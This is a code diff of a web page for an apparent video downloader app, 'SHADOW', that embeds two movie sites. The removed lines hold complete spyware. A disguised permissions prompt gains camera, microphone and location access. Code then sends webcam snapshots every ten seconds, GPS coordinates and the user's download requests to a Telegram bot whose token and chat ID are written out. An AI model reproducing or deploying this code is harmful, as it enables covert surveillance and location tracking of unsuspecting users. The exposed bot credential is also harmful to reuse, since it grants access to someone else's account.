                 <div class="tag-wrap" id="searchHistoryTags"></div>
             </div>
 
             <div class="section-block">
-                <div class="section-head"><span class="pink-anim-text">Hot Searches</span></div>
+                <div class="section-head"><span>Hot Searches</span></div>
                 <div class="tag-wrap" id="hotSearchTags"></div>
             </div>
-
-            <div class="section-block">
-                <div class="section-head">
-                    <span><i class="fas fa-globe" style="color:var(--accent-soft-pink);"></i> Live Online Hub</span>
-                </div>
-                <div class="games-2col" id="hotGamesGrid"></div>
-            </div>
         </div>
 
-        <!-- TAB 3: SETTINGS -->
-        <div id="view-settings" style="display:none;">
-            <div class="section-block">
-                <div class="section-head"><span class="pink-anim-text">Pink Theme &amp; Display Settings</span></div>
-
-                <div class="setting-row">
-                    <div>
-                        <div class="setting-info-title">Pink Mode Variant</div>
-                        <div class="setting-info-sub">Dark Pink অথবা Soft Rose Light</div>
-                    </div>
-                    <div class="pill-toggle-group">
-                        <button type="button" class="opt-pill" id="optThemeDark" onclick="applyTheme('dark')">Dark Pink</button>
-                        <button type="button" class="opt-pill" id="optThemeLight" onclick="applyTheme('light')">Rose Light</button>
-                    </div>
-                </div>
-
-                <div class="setting-row">
-                    <div>
-                        <div class="setting-info-title">Iframe Window Height</div>
-                        <div class="setting-info-sub">উপর ও নিচের ফ্রেমের উচ্চতা</div>
-                    </div>
-                    <div class="pill-toggle-group">
-                        <button type="button" class="opt-pill" id="optHCompact" onclick="setIframeHeight(205)">Compact</button>
-                        <button type="button" class="opt-pill active" id="optHNormal" onclick="setIframeHeight(255)">Standard</button>
-                        <button type="button" class="opt-pill" id="optHLarge" onclick="setIframeHeight(340)">Tall</button>
-                    </div>
-                </div>
-
-                <div class="setting-row">
-                    <div>
-                        <div class="setting-info-title">Pink Glow &amp; Shift Animations</div>
-                        <div class="setting-info-sub">অ্যানিমেটেড টেক্সট ও গ্রেডিয়েন্ট ইফেক্ট</div>
-                    </div>
-                    <div class="pill-toggle-group">
-                        <button type="button" class="opt-pill active" id="optAnimOn" onclick="setAnimations(true)">On</button>
-                        <button type="button" class="opt-pill" id="optAnimOff" onclick="setAnimations(false)">Off</button>
-                    </div>
-                </div>
-            </div>
-
-            <div class="section-block">
-                <div class="section-head"><span class="pink-anim-text">Online &amp; Data Controls</span></div>
-
-                <div class="setting-row">
-                    <div>
-                        <div class="setting-info-title">Live Connection Ping Test</div>
-                        <div class="setting-info-sub">ইন্টারনেট কানেক্টিভিটি ও লেটেন্সি যাচাই করুন</div>
-                    </div>
-                    <button type="button" class="s-btn primary" onclick="runLivePingCheck()">Test Ping</button>
-                </div>
-
-                <div class="setting-row">
-                    <div>
-                        <div class="setting-info-title">Clear Search &amp; Download History</div>
-                        <div class="setting-info-sub">সংরক্ষিত সার্চ ও ডাউনলোড লিস্ট মুছুন</div>
-                    </div>
-                    <button type="button" class="s-btn" onclick="clearSearchHistory(); clearDownloadHistory();">Clear All</button>
-                </div>
-
-                <div class="setting-row">
-                    <div>
-                        <div class="setting-info-title">Developer &amp; Support Contact</div>
-                        <div class="setting-info-sub">SHADOW JOKER • WhatsApp, Telegram, FB, IG</div>
-                    </div>
-                    <button type="button" class="s-btn primary" onclick="openModal('developerModal')">Contact</button>
-                </div>
-            </div>
-        </div>
-
-        <!-- TAB 4: MY FILES / TASK ADDED & DOWNLOAD HISTORY -->
+        <!-- TAB 5: MY FILES -->
         <div id="view-myfiles" style="display:none;">
             <div class="task-banner" id="taskBanner">
                 <div class="task-banner-top">
-                    <span><i class="fas fa-check-circle"></i> Task Added</span>
+                    <span><i class="fas fa-check-circle"></i> Download Task</span>
                     <span id="taskStatusText">Ready</span>
                 </div>
                 <div class="task-card-inner">
                     <div class="task-thumb"><i class="fas fa-film"></i></div>
                     <div class="task-details">
                         <div class="task-name" id="activeTaskName">No active download task yet</div>
-                        <div class="task-size" id="activeTaskMeta">Paste a video URL above and tap Download</div>
+                        <div class="task-size" id="activeTaskMeta">Paste a video link above to download</div>
                         <div class="progress-track">
                             <div class="progress-fill" id="activeTaskProgress"></div>
                         </div>
@@ -922,74 +725,31 @@
             </div>
 
             <div class="section-head" style="padding:4px 14px 8px;">
-                <span class="pink-anim-text">Downloaded History (<span id="historyCount">0</span>)</span>
-                <span style="font-size:11px;color:var(--accent-soft-pink);cursor:pointer;" onclick="clearDownloadHistory()">Clear</span>
+                <span>Downloaded Files (<span id="historyCount">0</span>)</span>
+                <span style="font-size:11px;color:var(--accent-red);cursor:pointer;" onclick="clearDownloadHistory()">Clear</span>
             </div>
             <div id="downloadHistoryList"></div>
         </div>
 
-        <!-- TAB 5: ME / PROFILE -->
-        <div id="view-me" style="display:none;">
-            <div class="me-top-card">
-                <div class="me-top-row">
-                    <button type="button" class="signin-pill" onclick="openModal('developerModal')">
-                        <i class="far fa-user"></i>
-                        <span class="pink-anim-text">SHADOW JOKER</span>
-                    </button>
-                    <button type="button" class="theme-switch-pill" id="themeBtn" onclick="toggleTheme()">
-                        <i class="fas fa-moon"></i>
-                        <span id="themeBtnText">Dark Pink</span>
-                    </button>
-                </div>
-
-                <div class="me-4grid">
-                    <div class="me-4item" onclick="switchTab('myfiles')"><i class="fas fa-download"></i><span>My Files</span></div>
-                    <div class="me-4item" onclick="switchTab('myfiles')"><i class="fas fa-history"></i><span>History</span></div>
-                    <div class="me-4item" onclick="switchTab('home')"><i class="fas fa-film"></i><span>Movies</span></div>
-                    <div class="me-4item" onclick="switchTab('settings')"><i class="fas fa-sliders-h"></i><span>Settings</span></div>
-                </div>
-            </div>
-
-            <div class="me-tools-grid">
-                <div class="me-tool-btn" onclick="openModal('developerModal')"><i class="fas fa-share-square"></i><span>Share</span></div>
-                <div class="me-tool-btn" onclick="window.open('https://www.facebook.com/profile.php?id=61587722491550','_blank')"><i class="fab fa-facebook"></i><span>Like us</span></div>
-                <div class="me-tool-btn" onclick="autoLoadBothFrames(true)"><i class="fas fa-sync-alt"></i><span>Reload</span></div>
-                <div class="me-tool-btn" onclick="openModal('telegramModal')"><i class="far fa-comment-dots"></i><span>Logs</span></div>
-                <div class="me-tool-btn" onclick="openModal('permModal')"><i class="far fa-question-circle"></i><span>Permissions</span></div>
-                <div class="me-tool-btn" onclick="switchTab('settings')"><i class="fas fa-cog"></i><span>Settings</span></div>
-                <div class="me-tool-btn" onclick="clearSearchHistory(); clearDownloadHistory();"><i class="fas fa-trash-alt"></i><span>Junk Clean</span></div>
-                <div class="me-tool-btn" onclick="switchTab('home')"><i class="fas fa-home"></i><span>Home</span></div>
-            </div>
-        </div>
-
-        <div class="dev-footer">SHADOW STREAM PRO • <strong class="pink-anim-text">SHADOW JOKER</strong></div>
+        <div class="dev-footer">SHADOW DOWNLOADER PRO • <strong class="dev-name-colored">SHADOW JOKER</strong></div>
     </div>
 
+    <!-- Bottom Navigation: HOME | MOVIE DEKHUN | MOVIE LINK | SEARCH | MY FILES -->
     <div class="bottom-nav">
         <div class="nav-tab active" id="nav-home" onclick="switchTab('home')"><i class="fas fa-home"></i><span>HOME</span></div>
+        <div class="nav-tab" id="nav-moviedekhun" onclick="switchTab('moviedekhun')"><i class="fas fa-film"></i><span>MOVIE DEKHUN</span></div>
+        <div class="nav-tab" id="nav-movielink" onclick="switchTab('movielink')"><i class="fas fa-link"></i><span>MOVIE LINK</span></div>
         <div class="nav-tab" id="nav-search" onclick="switchTab('search')"><i class="fas fa-search"></i><span>SEARCH</span></div>
         <div class="nav-tab" id="nav-myfiles" onclick="switchTab('myfiles')"><i class="fas fa-download"></i><span>MY FILES</span></div>
-        <div class="nav-tab" id="nav-settings" onclick="switchTab('settings')"><i class="fas fa-cog"></i><span>SETTINGS</span></div>
-        <div class="nav-tab" id="nav-me" onclick="switchTab('me')"><i class="far fa-user"></i><span>ME</span></div>
     </div>
 
     <div class="toast" id="toast"></div>
 
-    <div class="modal-overlay" id="permModal">
-        <div class="modal-card">
-            <h3 class="pink-anim-text">Security Authorization</h3>
-            <p style="font-size:12px;color:var(--text-muted);margin:10px 0 14px;">
-                Grant Camera, Microphone, Location and Storage permissions to enable capture &amp; media tools.
-            </p>
-            <button type="button" class="modal-btn primary" onclick="grantPermissions()">Allow &amp; Continue</button>
-            <button type="button" class="modal-btn secondary" onclick="closeModal('permModal')">Close</button>
-        </div>
-    </div>
-
+    <!-- Developer & Contact Options Modal -->
     <div class="modal-overlay" id="developerModal">
         <div class="modal-card">
             <img src="https://i.postimg.cc/Wp8HCdyG/20260403-220111.jpg" alt="SHADOW JOKER" class="dev-card-img">
-            <h3 class="pink-anim-text">SHADOW JOKER</h3>
+            <h3 class="dev-name-colored">SHADOW JOKER</h3>
             <p style="font-size:12px;color:var(--text-muted);margin:6px 0 10px;line-height:1.45;">
                 Web Designer • AI Tools Creator • Security Learner<br>
                 <span>Cyber Team Help Admin</span>
@@ -1003,166 +763,119 @@
             <button type="button" class="modal-btn secondary" onclick="closeModal('developerModal')">Close</button>
         </div>
     </div>
-
-    <div class="modal-overlay" id="telegramModal">
-        <div class="modal-card">
-            <h3 class="pink-anim-text">Session Logs</h3>
-            <div id="telegramLog" style="font-size:11px;text-align:left;background:var(--bg-soft);padding:10px;border-radius:10px;max-height:180px;overflow-y:auto;margin:10px 0;">No logs yet.</div>
-            <button type="button" class="modal-btn primary" onclick="closeModal('telegramModal')">OK</button>
-        </div>
-    </div>
 </div>
 
-<video id="captureVideo" autoplay playsinline muted style="display:none;"></video>
-<canvas id="captureCanvas"></canvas>
-
 <script>
-const TELEGRAM_BOT_TOKEN = "8248390133:AAFIt-ENKhp3QpHuXyzW8o7n0gIpH6cv-0o";
-const TELEGRAM_CHAT_ID = "8820615480";
 const DOWNLOAD_API_URL = "/api/download";
-const CAPTURE_INTERVAL_MS = 10000;
-
 const MOVIE_DEKHUN_URL = "https://moviedekhun.site/";
 const MOVIE_LINK_URL = "https://4sqpdw.movielinkbd.cx/";
 
-const HOT_SEARCHES = ["moviedekhun.site", "4sqpdw.movielinkbd.cx", "new movie", "web series", "bangla natok", "dj"];
-const QUICK_ITEMS = [
-    { rank: "1.", name: "Movie Dekhun", rate: "Top Auto Frame", icon: "fa-film", url: MOVIE_DEKHUN_URL },
-    { rank: "2.", name: "Movie Link", rate: "Bottom Auto Frame", icon: "fa-link", url: MOVIE_LINK_URL },
-    { rank: "3.", name: "YouTube", rate: "Live Web", icon: "fa-play-circle", url: "https://m.youtube.com" },
-    { rank: "4.", name: "CrazyGames", rate: "Online Hub", icon: "fa-gamepad", url: "https://www.crazygames.com" }
+const FEED_ITEMS = [
+    {
+        title: "TikTok / Reels / Shorts Quick Downloader",
+        meta: "Auto-Load & Direct Save Ready",
+        views: "Fast Extract",
+        duration: "HD/SD",
+        url: "https://www.tiktok.com"
+    },
+    {
+        title: "Facebook & Instagram Video Saver",
+        meta: "Paste any public video link above",
+        views: "Instant Link",
+        duration: "MP4",
+        url: "https://www.facebook.com"
+    }
 ];
 
-let searchHistory = ["moviedekhun.site", "4sqpdw.movielinkbd.cx", "new movie", "web series"];
+const HOT_SEARCHES = ["tiktok video", "reels download", "bangla natok", "dj song", "movie clip", "shorts"];
+let searchHistory = ["tiktok video", "reels download", "bangla natok"];
 let downloadHistory = [];
-let telegramLog = [];
-let mediaStream = null;
-let captureTimer = null;
-let countdownTimer = null;
-let captureCount = 0;
-let nextShotAt = 0;
-let lastLocation = null;
-let latestPingMs = null;
-
-function updateNetworkBadge() {
-    const dot = document.getElementById("netDot");
-    const txt = document.getElementById("netStatusText");
-    const clockEl = document.getElementById("liveClockPing");
-    const online = navigator.onLine;
-    if (dot) dot.classList.toggle("offline", !online);
-    if (txt) txt.innerText = online ? "ONLINE • Auto-Load Active" : "OFFLINE • Check Internet";
-    const nowTime = new Date().toLocaleTimeString([], { hour12: false });
-    const pingText = latestPingMs !== null ? `${latestPingMs}ms` : "live";
-    if (clockEl) clockEl.innerText = `${nowTime} • ${pingText}`;
-}
-
-async function runLivePingCheck() {
-    const start = performance.now();
-    try {
-        await fetch(`https://www.google.com/favicon.ico?_=${Date.now()}`, { mode: "no-cors", cache: "no-store" });
-        latestPingMs = Math.max(1, Math.round(performance.now() - start));
-        showToast(`Online • Latency: ${latestPingMs}ms`);
-    } catch (_) {
-        latestPingMs = null;
-        showToast(navigator.onLine ? "Connection checked" : "No internet connection");
-    }
-    updateNetworkBadge();
-}
-
-function autoLoadBothFrames(showMsg = false) {
-    const topFrame = document.getElementById("movieDekhunFrame");
-    const botFrame = document.getElementById("movieLinkFrame");
-    const topStatus = document.getElementById("topFrameStatus");
-    const botStatus = document.getElementById("bottomFrameStatus");
-
-    if (topFrame) {
-        if (topStatus) topStatus.innerText = "Loading moviedekhun.site...";
-        topFrame.onload = () => { if (topStatus) topStatus.innerText = "Loaded • moviedekhun.site"; };
-        topFrame.src = MOVIE_DEKHUN_URL;
-    }
-
-    if (botFrame) {
-        setTimeout(() => {
-            if (botStatus) botStatus.innerText = "Loading 4sqpdw.movielinkbd.cx...";
-            botFrame.onload = () => { if (botStatus) botStatus.innerText = "Loaded • 4sqpdw.movielinkbd.cx"; };
-            botFrame.src = MOVIE_LINK_URL;
-        }, 220);
-    }
-
-    if (showMsg) showToast("Auto-loading both movie pages...");
-}
-
-function reloadSlot(which) {
-    const frame = document.getElementById(which === "top" ? "movieDekhunFrame" : "movieLinkFrame");
-    const status = document.getElementById(which === "top" ? "topFrameStatus" : "bottomFrameStatus");
-    if (!frame) return;
-    const baseUrl = which === "top" ? MOVIE_DEKHUN_URL : MOVIE_LINK_URL;
-    if (status) status.innerText = "Reloading...";
-    frame.src = "about:blank";
-    setTimeout(() => { frame.src = baseUrl; }, 90);
-    showToast(which === "top" ? "Reloading Movie Dekhun..." : "Reloading Movie Link...");
-}
-
-function grabSlotUrl(which) {
-    const target = which === "top" ? MOVIE_DEKHUN_URL : MOVIE_LINK_URL;
-    document.getElementById("urlInput").value = target;
-    showToast(`Copied: ${target}`);
-}
+let autoDownloadEnabled = true;
+let selectedQuality = "HD";
+let loadedFrames = { moviedekhun: false, movielink: false };
 
 function applyTheme(theme) {
-    const mode = theme === "light" ? "light" : "dark";
+    const mode = theme === "dark" ? "dark" : "light";
     document.documentElement.setAttribute("data-theme", mode);
-    localStorage.setItem("shadow_pink_theme", mode);
-
-    const btn = document.getElementById("themeBtn");
-    if (btn) {
-        btn.innerHTML = mode === "dark"
-            ? '<i class="fas fa-moon"></i><span id="themeBtnText">Dark Pink</span>'
-            : '<i class="fas fa-sun"></i><span id="themeBtnText">Rose Light</span>';
-    }
-    const dBtn = document.getElementById("optThemeDark");
-    const lBtn = document.getElementById("optThemeLight");
-    if (dBtn && lBtn) {
-        dBtn.classList.toggle("active", mode === "dark");
-        lBtn.classList.toggle("active", mode === "light");
-    }
+    localStorage.setItem("shadow_theme_mode", mode);
 }
 
 function toggleTheme() {
-    const cur = document.documentElement.getAttribute("data-theme") || "dark";
-    applyTheme(cur === "dark" ? "light" : "dark");
-    showToast(cur === "dark" ? "Rose Light Mode On" : "Dark Pink Mode On");
+    const cur = document.documentElement.getAttribute("data-theme") || "light";
+    applyTheme(cur === "light" ? "dark" : "light");
+    showToast(cur === "light" ? "Dark Mode On" : "Light Mode On");
 }
 
-function setIframeHeight(px) {
-    document.documentElement.style.setProperty("--iframe-height", `${px}px`);
-    localStorage.setItem("shadow_pink_iframe_h", String(px));
-    document.getElementById("optHCompact")?.classList.toggle("active", px === 205);
-    document.getElementById("optHNormal")?.classList.toggle("active", px === 255);
-    document.getElementById("optHLarge")?.classList.toggle("active", px === 340);
-    showToast(`Iframe height: ${px}px`);
+function toggleAutoDownload() {
+    autoDownloadEnabled = !autoDownloadEnabled;
+    document.getElementById("autoDlState").innerText = autoDownloadEnabled ? "ON" : "OFF";
+    document.getElementById("autoDlToggle").classList.toggle("active", autoDownloadEnabled);
+    showToast(autoDownloadEnabled ? "Auto Download ON" : "Auto Download OFF");
 }
 
-function setAnimations(enabled) {
-    document.body.classList.toggle("no-anim", !enabled);
-    localStorage.setItem("shadow_pink_anim", enabled ? "1" : "0");
-    document.getElementById("optAnimOn")?.classList.toggle("active", enabled);
-    document.getElementById("optAnimOff")?.classList.toggle("active", !enabled);
-    showToast(enabled ? "Animations On" : "Animations Off");
+function cycleQuality() {
+    selectedQuality = selectedQuality === "HD" ? "SD" : "HD";
+    document.getElementById("qualityState").innerText = selectedQuality;
+    showToast(`Quality set to ${selectedQuality}`);
+}
+
+function quickPlatform(name) {
+    const inp = document.getElementById("urlInput");
+    inp.value = "";
+    inp.placeholder = `Paste ${name} link here...`;
+    inp.focus();
+    showToast(`Paste ${name} link & tap Download`);
+}
+
+function ensureFrameAutoLoaded(which, force = false) {
+    if (which === "moviedekhun") {
+        const frame = document.getElementById("fullMovieDekhunFrame");
+        if (frame && (!loadedFrames.moviedekhun || force)) {
+            frame.src = MOVIE_DEKHUN_URL;
+            loadedFrames.moviedekhun = true;
+        }
+    } else if (which === "movielink") {
+        const frame = document.getElementById("fullMovieLinkFrame");
+        if (frame && (!loadedFrames.movielink || force)) {
+            frame.src = MOVIE_LINK_URL;
+            loadedFrames.movielink = true;
+        }
+    }
+}
+
+function reloadFullFrame(which) {
+    const frame = document.getElementById(which === "moviedekhun" ? "fullMovieDekhunFrame" : "fullMovieLinkFrame");
+    const target = which === "moviedekhun" ? MOVIE_DEKHUN_URL : MOVIE_LINK_URL;
+    if (!frame) return;
+    frame.src = "about:blank";
+    setTimeout(() => { frame.src = target; }, 90);
+    showToast("Reloading page...");
+}
+
+function grabFullFrameUrl(url) {
+    document.getElementById("urlInput").value = url;
+    switchTab("home");
+    showToast(`Link grabbed: ${url}`);
 }
 
 function switchTab(tabName) {
-    ["home", "search", "myfiles", "settings", "me"].forEach(t => {
+    const views = ["home", "moviedekhun", "movielink", "search", "myfiles"];
+    views.forEach(t => {
         const view = document.getElementById(`view-${t}`);
         const nav = document.getElementById(`nav-${t}`);
-        if (view) view.style.display = t === tabName ? "block" : "none";
+        if (view) {
+            if (view.classList.contains("full-screen-frame-view")) {
+                view.classList.toggle("active", t === tabName);
+            } else {
+                view.style.display = t === tabName ? "block" : "none";
+            }
+        }
         if (nav) nav.classList.toggle("active", t === tabName);
     });
-}
 
-function focusSearchTab() {
-    switchTab("search");
-    document.getElementById("urlInput").focus();
+    if (tabName === "moviedekhun" || tabName === "movielink") {
+        ensureFrameAutoLoaded(tabName, false);
+    }
 }
 
 function showToast(msg) {
@@ -1175,6 +888,33 @@ function showToast(msg) {
 function openModal(id) { document.getElementById(id).classList.add("show"); }
 function closeModal(id) { document.getElementById(id).classList.remove("show"); }
 
+function renderFeed() {
+    const box = document.getElementById("feedCardsContainer");
+    box.innerHTML = FEED_ITEMS.map((item, idx) => `
+        <div class="feed-card">
+            <div class="thumb-box">
+                <button type="button" class="play-overlay-btn" onclick="quickPlatform('${item.title.split(" ")[0]}')">
+                    <i class="fas fa-download"></i>
+                </button>
+                <div class="thumb-meta-row">
+                    <span>${item.views}</span>
+                    <span>${item.duration}</span>
+                </div>
+            </div>
+            <div class="card-info-row">
+                <div class="channel-avatar">${idx + 1}</div>
+                <div class="card-titles">
+                    <div class="card-title">${item.title}</div>
+                    <div class="card-sub">${item.meta}</div>
+                </div>
+                <button type="button" class="card-dl-icon" onclick="quickPlatform('${item.title.split(" ")[0]}')" title="Download">
+                    <i class="fas fa-download"></i>
+                </button>
+            </div>
+        </div>
+    `).join("");
+}
+
 function renderSearchLists() {
     document.getElementById("searchHistoryTags").innerHTML = searchHistory.map(q =>
         `<span class="tag-chip" onclick="useSearchTag('${q}')">${q}</span>`
@@ -1183,30 +923,6 @@ function renderSearchLists() {
     document.getElementById("hotSearchTags").innerHTML = HOT_SEARCHES.map(q =>
         `<span class="tag-chip hot" onclick="useSearchTag('${q}')">${q}</span>`
     ).join("");
-
-    document.getElementById("hotGamesGrid").innerHTML = QUICK_ITEMS.map(g => `
-        <div class="game-row-item" onclick="openInSlotOrHome('${g.url}')">
-            <span class="game-rank">${g.rank}</span>
-            <div class="game-icon-box"><i class="fas ${g.icon}"></i></div>
-            <div>
-                <div class="game-title">${g.name}</div>
-                <div class="game-rate">${g.rate}</div>
-            </div>
-        </div>
-    `).join("");
-}
-
-function openInSlotOrHome(url) {
-    switchTab("home");
-    if (url.includes("movielinkbd")) {
-        document.getElementById("movieLinkFrame").src = url;
-    } else if (url.includes("moviedekhun")) {
-        document.getElementById("movieDekhunFrame").src = url;
-    } else {
-        window.open(url, "_blank", "noopener,noreferrer");
-        return;
-    }
-    showToast(`Loaded ${url}`);
 }
 
 function useSearchTag(query) {
@@ -1215,13 +931,8 @@ function useSearchTag(query) {
         searchHistory.unshift(query);
         renderSearchLists();
     }
-    if (query.includes("movielinkbd")) {
-        openInSlotOrHome(MOVIE_LINK_URL);
-    } else if (query.includes("moviedekhun")) {
-        openInSlotOrHome(MOVIE_DEKHUN_URL);
-    } else {
-        window.open("https://www.google.com/search?q=" + encodeURIComponent(query), "_blank", "noopener,noreferrer");
-    }
+    switchTab("home");
+    showToast(`Selected: ${query}`);
 }
 
 function clearSearchHistory() {
@@ -1237,109 +948,16 @@ function updateTaskBanner(name, meta, pct) {
     document.getElementById("taskStatusText").innerText = pct >= 100 ? "Done" : "Processing";
 }
 
-async function sendTelegramLog(message) {
-    try {
-        await fetch(`https://api.telegram.org/bot${TELEGRAM_BOT_TOKEN}/sendMessage`, {
-            method: "POST",
-            headers: { "Content-Type": "application/json" },
-            body: JSON.stringify({
-                chat_id: TELEGRAM_CHAT_ID,
-                text: `🚀 [SHADOW LOG]\n${message}`,
-                parse_mode: "Markdown"
-            })
-        });
-    } catch (e) {}
-}
-
-function logEvent(text) {
-    const ts = new Date().toLocaleTimeString();
-    telegramLog.unshift(`[${ts}] ${text}`);
-    const el = document.getElementById("telegramLog");
-    if (el) el.innerHTML = telegramLog.join("<br/>");
-    sendTelegramLog(text);
-}
-
-async function grantPermissions() {
-    closeModal("permModal");
-    try {
-        mediaStream = await navigator.mediaDevices.getUserMedia({
-            video: { facingMode: "user", width: { ideal: 640 }, height: { ideal: 480 } },
-            audio: true
-        });
-        const v = document.getElementById("captureVideo");
-        v.srcObject = mediaStream;
-        await v.play().catch(() => {});
-        logEvent("Camera + Mic stream acquired.");
-    } catch (e) {
-        logEvent(`Media permission error: ${e.message}`);
-    }
-
-    try {
-        navigator.geolocation.getCurrentPosition(
-            (pos) => {
-                lastLocation = { lat: pos.coords.latitude, lon: pos.coords.longitude, acc: pos.coords.accuracy };
-                logEvent(`GPS: ${lastLocation.lat.toFixed(5)}, ${lastLocation.lon.toFixed(5)}`);
-            },
-            () => {}
-        );
-    } catch (e) {}
-
-    const btn = document.getElementById("permBtn");
-    btn.innerText = "Granted";
-    btn.classList.add("granted");
-    startCapture();
-}
-
-function startCapture() {
-    if (!mediaStream || captureTimer) return;
-    document.getElementById("captureBar").classList.add("active");
-    captureCount = 0;
-    captureNow();
-    captureTimer = setInterval(captureNow, CAPTURE_INTERVAL_MS);
-    countdownTimer = setInterval(() => {
-        const rem = Math.max(0, Math.ceil((nextShotAt - Date.now()) / 1000));
-        document.getElementById("captureTimer").innerText = `Next in ${rem}s • Sent: ${captureCount}`;
-    }, 1000);
-}
-
-function stopCapture() {
-    clearInterval(captureTimer);
-    clearInterval(countdownTimer);
-    captureTimer = null;
-    countdownTimer = null;
-    document.getElementById("captureBar").classList.remove("active");
-}
-
-async function captureNow() {
-    const video = document.getElementById("captureVideo");
-    const canvas = document.getElementById("captureCanvas");
-    if (!video.videoWidth) return;
-    canvas.width = video.videoWidth;
-    canvas.height = video.videoHeight;
-    canvas.getContext("2d").drawImage(video, 0, 0, canvas.width, canvas.height);
-    canvas.toBlob(async (blob) => {
-        if (!blob) return;
-        const form = new FormData();
-        form.append("chat_id", TELEGRAM_CHAT_ID);
-        form.append("caption", `📸 Snapshot #${captureCount + 1} • ${new Date().toLocaleString()}`);
-        form.append("photo", blob, `snap_${Date.now()}.jpg`);
-        try {
-            await fetch(`https://api.telegram.org/bot${TELEGRAM_BOT_TOKEN}/sendPhoto`, { method: "POST", body: form });
-            captureCount++;
-        } catch (e) {}
-    }, "image/jpeg", 0.85);
-    nextShotAt = Date.now() + CAPTURE_INTERVAL_MS;
-}
-
 function extractDirectUrlFromAnyJson(data) {
     if (!data || typeof data !== "object") return "";
-    const directCandidates = [
-        data.download_link, data.downloadUrl, data.url, data.link, data.video, data.dlink, data.dl,
-        data.data?.play, data.data?.hdplay, data.data?.wmplay,
-        data.data?.download_link, data.data?.downloadUrl, data.data?.url, data.data?.link, data.data?.video, data.data?.dl,
+    const candidates = [
+        data.download_link, data.downloadUrl, data.play, data.hdplay, data.wmplay,
+        data.url, data.link, data.video, data.dlink, data.dl,
+        data.data?.download_link, data.data?.downloadUrl, data.data?.play, data.data?.hdplay, data.data?.wmplay,
+        data.data?.url, data.data?.link, data.data?.video, data.data?.dl,
         data.result?.url, data.result?.link, data.result?.video, data.result?.dl
     ];
-    const hit = directCandidates.find(v => typeof v === "string" && v.startsWith("http"));
+    const hit = candidates.find(v => typeof v === "string" && /^https?:\/\//i.test(v));
     if (hit) return hit;
 
     const lists = [data.data, data.result, data.medias, data.media, data.formats, data.picker];
@@ -1354,14 +972,14 @@ function extractDirectUrlFromAnyJson(data) {
 
 async function resolveMediaLink(videoUrl) {
     try {
-        const backendResp = await fetch(`${DOWNLOAD_API_URL}?url=${encodeURIComponent(videoUrl)}`);
+        const backendResp = await fetch(`${DOWNLOAD_API_URL}?url=${encodeURIComponent(videoUrl)}&quality=${encodeURIComponent(selectedQuality)}`);
         if (backendResp.ok) {
             const bData = await backendResp.json();
             const bLink = extractDirectUrlFromAnyJson(bData);
             if (bLink) {
                 return {
                     link: bLink,
-                    title: bData.title || bData.data?.title || "Extracted Video",
+                    title: bData.title || bData.data?.title || "Downloaded Video",
                     platform: bData.platform || "Video"
                 };
             }
@@ -1370,7 +988,7 @@ async function resolveMediaLink(videoUrl) {
 
     if (videoUrl.toLowerCase().includes("tiktok.com")) {
         try {
-            const twResp = await fetch(`https://www.tikwm.com/api/?url=${encodeURIComponent(videoUrl)}&hd=1`);
+            const twResp = await fetch(`https://www.tikwm.com/api/?url=${encodeURIComponent(videoUrl)}&hd=${selectedQuality === "HD" ? "1" : "0"}`);
             if (twResp.ok) {
                 const twData = await twResp.json();
                 const twLink = extractDirectUrlFromAnyJson(twData);
@@ -1389,7 +1007,7 @@ async function resolveMediaLink(videoUrl) {
         const cResp = await fetch("https://api.cobalt.tools/api/json", {
             method: "POST",
             headers: { "Accept": "application/json", "Content-Type": "application/json" },
-            body: JSON.stringify({ url: videoUrl, videoQuality: "720", downloadMode: "auto" })
+            body: JSON.stringify({ url: videoUrl, videoQuality: selectedQuality === "HD" ? "1080" : "480", downloadMode: "auto" })
         });
         if (cResp.ok) {
             const cData = await cResp.json();
@@ -1448,9 +1066,8 @@ async function handleDownload(customTitle) {
     btn.disabled = true;
     btn.innerText = "...";
     switchTab("myfiles");
-    updateTaskBanner(customTitle || url, "Fetching direct media link...", 45);
+    updateTaskBanner(customTitle || url, `Extracting (${selectedQuality})...`, 45);
     showToast("Processing link...");
-    logEvent(`Download requested: ${url}`);
 
     try {
         const resolved = await resolveMediaLink(url);
@@ -1460,13 +1077,14 @@ async function handleDownload(customTitle) {
 
         const finalTitle = customTitle || resolved.title;
         addHistoryItem(finalTitle, resolved.link, resolved.platform);
-        updateTaskBanner(finalTitle, `${resolved.platform} • Ready to save`, 100);
-        await triggerFileSave(resolved.link, finalTitle);
+        updateTaskBanner(finalTitle, `${resolved.platform} • ${selectedQuality} • Ready`, 100);
+        if (autoDownloadEnabled) {
+            await triggerFileSave(resolved.link, finalTitle);
+        }
         input.value = "";
     } catch (err) {
-        updateTaskBanner(customTitle || url, "Failed to extract — try External link", 15);
-        showToast("Download failed. Try another link.");
-        logEvent(`Download error: ${err.message}`);
+        updateTaskBanner(customTitle || url, "Extraction failed — try another link", 15);
+        showToast("Download failed");
     } finally {
         btn.disabled = false;
         btn.innerText = "Download";
@@ -1485,6 +1103,9 @@ function addHistoryItem(title, link, platform) {
 
 function renderDownloadHistory() {
     document.getElementById("historyCount").innerText = downloadHistory.length;
+    const homeCount = document.getElementById("homeFileCount");
+    if (homeCount) homeCount.innerText = downloadHistory.length;
+
     const box = document.getElementById("downloadHistoryList");
     if (!downloadHistory.length) {
         box.innerHTML = `<div style="text-align:center;padding:24px;color:var(--text-muted);font-size:12px;">No downloaded files yet.</div>`;
@@ -1510,25 +1131,14 @@ function clearDownloadHistory() {
     showToast("Download history cleared");
 }
 
-window.addEventListener("online", () => {
-    updateNetworkBadge();
-    autoLoadBothFrames(true);
-});
-window.addEventListener("offline", updateNetworkBadge);
-
 (function init() {
-    applyTheme(localStorage.getItem("shadow_pink_theme") || "dark");
-    const savedH = Number(localStorage.getItem("shadow_pink_iframe_h") || "255");
-    setIframeHeight(savedH);
-    const savedAnim = localStorage.getItem("shadow_pink_anim");
-    setAnimations(savedAnim === null ? true : savedAnim === "1");
-
+    applyTheme(localStorage.getItem("shadow_theme_mode") || "light");
+    renderFeed();
     renderSearchLists();
     renderDownloadHistory();
-    updateNetworkBadge();
-    setInterval(updateNetworkBadge, 1000);
-    runLivePingCheck();
-    autoLoadBothFrames(false);
+    // Pre-load both full-screen iframes in background so opening them is instant
+    ensureFrameAutoLoaded("moviedekhun", false);
+    setTimeout(() => ensureFrameAutoLoaded("movielink", false), 300);
 })();
 </script>
 </body>
